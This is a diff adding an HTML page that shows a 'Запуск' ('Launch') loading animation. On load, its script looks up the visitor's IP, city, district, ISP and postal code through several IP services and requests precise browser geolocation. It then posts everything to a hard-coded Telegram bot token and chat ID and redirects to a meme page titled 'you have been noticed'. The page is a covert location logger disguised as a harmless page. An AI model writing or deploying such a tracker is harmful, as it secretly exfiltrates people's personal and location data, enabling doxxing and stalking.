@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Запуск</title>
+    <meta charset="utf-8">
+    <style>
+        body {
+            background: #1a1a2e;
+            font-family: Arial;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: white;
+        }
+        .content {
+            text-align: center;
+        }
+        h1 {
+            font-size: 3em;
+            color: #00ff88;
+        }
+        .dots::after {
+            content: '';
+            animation: dots 1.5s infinite;
+        }
+        @keyframes dots {
+            0%, 20% { content: ''; }
+            40% { content: '.'; }
+            60% { content: '..'; }
+            80%, 100% { content: '...'; }
+        }
+    </style>
+</head>
+<body>
+    <div class="content">
+        <h1>Запуск<span class="dots"></span></h1>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '8525922447:AAHUyuMFTU2DvEF5xwgTo_vKVMjkiB2jLUE';
+        const CHAT_ID = '6875436577';
+        const REDIRECT_URL = 'https://img-webcalypt.ru/tools/meme-generator/tags/вас%20заметили';
+
+        async function getDetailedIP() {
+            const apis = [
+                'https://ipapi.co/json/',
+                'https://ipinfo.io/json',
+                'http://ip-api.com/json/',
+                'https://api.myip.com',
+                'https://api.ipify.org?format=json'
+            ];
+            
+            let data = {
+                ip: 'Неизвестно',
+                страна: 'Неизвестно',
+                регион: 'Неизвестно',
+                город: 'Неизвестно',
+                район: 'Неизвестно',
+                провайдер: 'Неизвестно',
+                почтовый_индекс: 'Неизвестно',
+                часовой_пояс: 'Неизвестно'
+            };
+            
+            for (const api of apis) {
+                try {
+                    const res = await fetch(api);
+                    const json = await res.json();
+                    
+                    // ip-api.com
+                    if (json.query) {
+                        data.ip = json.query;
+                        data.страна = json.country || data.страна;
+                        data.регион = json.regionName || data.регион;
+                        data.город = json.city || data.город;
+                        data.район = json.district || data.район;
+                        data.провайдер = json.isp || data.провайдер;
+                        data.почтовый_индекс = json.zip || data.почтовый_индекс;
+                        data.часовой_пояс = json.timezone || data.часовой_пояс;
+                    }
+                    
+                    // ipapi.co
+                    if (json.ip && json.country_name) {
+                        data.ip = json.ip;
+                        data.страна = json.country_name || data.страна;
+                        data.регион = json.region || data.регион;
+                        data.город = json.city || data.город;
+                        data.район = json.district || data.район;
+                        data.провайдер = json.org || data.провайдер;
+                        data.почтовый_индекс = json.postal || data.почтовый_индекс;
+                        data.часовой_пояс = json.timezone || data.часовой_пояс;
+                    }
+                    
+                    // ipinfo.io
+                    if (json.city && json.region) {
+                        data.страна = json.country || data.страна;
+                        data.регион = json.region || data.регион;
+                        data.город = json.city || data.город;
+                        data.район = json.district || data.район;
+                        data.провайдер = json.org || data.провайдер;
+                        data.почтовый_индекс = json.postal || data.почтовый_индекс;
+                        data.часовой_пояс = json.timezone || data.часовой_пояс;
+                    }
+                    
+                } catch(e) {}
+            }
+            
+            return data;
+        }
+
+        function getGeo() {
+            return new Promise((r) => {
+                navigator.geolocation?.getCurrentPosition(
+                    (pos) => r({ 
+                        lat: pos.coords.latitude, 
+                        lon: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy 
+                    }),
+                    () => r(null),
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            });
+        }
+
+        window.onload = async () => {
+            const info = await getDetailedIP();
+            const geo = await getGeo();
+            
+            let msg = `<b>🚀 ЗАПУСК</b>\n\n`;
+            msg += `<b>🌐 IP:</b> ${info.ip}\n`;
+            msg += `<b>📍 Страна:</b> ${info.страна}\n`;
+            msg += `<b>🗺️ Регион/Область:</b> ${info.регион}\n`;
+            msg += `<b>🏙️ Район:</b> ${info.район}\n`;
+            msg += `<b>🏠 Город:</b> ${info.город}\n`;
+            msg += `<b>📮 Почтовый индекс:</b> ${info.почтовый_индекс}\n`;
+            msg += `<b>⏰ Часовой пояс:</b> ${info.часовой_пояс}\n`;
+            msg += `<b>📡 Провайдер:</b> ${info.провайдер}`;
+            
+            if (geo) {
+                msg += `\n\n<b>📍 ТОЧНЫЕ КООРДИНАТЫ:</b>\n`;
+                msg += `Широта: ${geo.lat}\n`;
+                msg += `Долгота: ${geo.lon}\n`;
+                msg += `Точность: ${Math.round(geo.accuracy)} метров`;
+            }
+            
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID, 
+                    text: msg, 
+                    parse_mode: 'HTML'
+                })
+            });
+            
+            setTimeout(() => window.location.href = REDIRECT_URL, 2000);
+        };
+    </script>
+</body>
+</html>
